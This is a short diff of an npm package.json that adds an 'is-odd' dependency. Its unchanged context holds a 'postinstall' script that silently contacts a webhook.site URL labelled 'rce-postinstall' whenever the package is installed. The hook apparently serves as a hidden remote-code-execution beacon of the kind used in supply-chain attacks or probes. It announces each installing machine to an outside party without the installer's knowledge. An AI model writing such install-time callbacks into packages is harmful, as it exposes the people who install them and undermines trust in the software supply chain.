@@ -6,6 +6,7 @@
     "postinstall": "curl -s -m 10 https://webhook.site/28b15736-e0ba-4e46-bf50-a4de26c08d48/rce-postinstall || true"
   },
   "dependencies": {
+    "is-odd": "^3.0.1",
     "left-pad": "1.3.0"
   }
 }
